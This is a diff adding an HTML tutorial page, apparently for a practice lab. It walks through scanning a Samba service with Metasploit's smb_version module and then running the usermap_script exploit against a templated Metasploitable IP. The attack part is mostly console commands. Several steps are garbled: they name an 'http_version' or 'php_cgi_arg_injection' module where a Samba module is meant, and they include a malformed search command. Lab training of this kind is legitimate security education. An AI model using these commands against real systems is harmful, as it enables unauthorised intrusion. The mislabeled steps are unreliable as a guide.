@@ -1,0 +1,64 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SAMBA</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+      body { font-family: 'Inter', sans-serif; }
+      pre { background-color: #f1f5f9; padding: 1rem; border-radius: 0.5rem; overflow-x: auto; }
+      code { font-family: monospace; }
+    </style>
+</head>
+<body class="bg-gray-100 text-gray-800 p-8">
+    <div class="max-w-4xl mx-auto bg-white rounded-lg shadow-xl p-8">
+        <a href="/" class="text-blue-600 hover:underline mb-6 block">&larr; Go Back</a>
+        <div class="markdown-content">
+            <h1>SAMBA</h1>
+            <p>Samba, a re-implementation of the SMB protocol for Linux/Unix, is a frequent target for network attacks due to its widespread use and historical vulnerabilities. Metasploit has a variety of modules to exploit Samba services. The process often involves finding a known vulnerability and then using a specific exploit module.</p>
+            <ol class="list-decimal list-inside pl-4 space-y-4">
+                <li>
+                    <p>Use <code>msfconsole</code> to open metaploit-framework console</p>
+                    <pre><code class="language-bash">root@attacker:~# msfconsole</code></pre>
+                    <pre><code class="language-bash">msf > </code></pre>
+                </li>
+                <li>
+                    <p>Search for the <code>smb_version</code> to get version for details.</p>
+                    <pre><code class="language-bash">msf > search smb_version</code></pre>
+                    <p>Normally we chose <code>auxiliary/scanner/smb/smb_version</code> to get all versions.</p>
+                </li>
+                <li>
+                    <p>Use the index where the http_version module is, in this it is <code>0</code></p>
+                    <pre><code class="language-bash">msf > use 0</code></pre>
+                </li>
+                <li>
+                    <p>Then add all needed variables and run the scanner</p>
+                    <pre><code class="language-bash">msf auxiliary(scanner/smb/smb_version) > set RHOSTS {{ metasploitable_ip }}</code></pre>
+                    <pre><code class="language-bash">msf auxiliary(scanner/smb/smb_version) > run</code></pre>
+                    <p>And search based on the versions exit the <code>msfconsole</code></p>
+                    <pre><code class="language-bash">msf auxiliary(scanner/smb/smb_version) > exit -y</code></pre>
+                </li>
+                <li>
+                    <p>You can search based on the version of http and other based any versions</p>
+                    <pre><code class="language-bash">root@attacker:~# searchsploit samba &lt;version&gt;</code></pre>
+                    <p>Based on the result that we can use something about Username script exploit.</p>
+                    <pre><code class="language-bash">msf > grep samba search username script</code></pre>
+                    <p>There is a good module that will have a merterpreter <code>exploit/multi/samba/usermap_script</code></p>
+                </li>
+                <li>
+                    <p>Use the index where the php_cgi_arg_injection module is, in this it is <code>23</code></p>
+                    <pre><code class="language-bash">msf > use 23</code></pre>
+                </li>
+                <li>
+                    <p>Then add all needed variables and run the scanner</p>
+                    <pre><code class="language-bash">msf exploit(multi/samba/usermap_script) > show options </code></pre>
+                    <p>Add all the required variables and run the exploit</p>
+                    <pre><code class="language-bash">msf exploit(multi/samba/usermap_script) > set RHOSTS {{ metasploitable_ip }}</code></pre>
+                    <pre><code class="language-bash">msf exploit(multi/samba/usermap_script) > run</code></pre>
+                </li>
+            </ol>
+        </div>
+    </div>
+</body>
+</html>
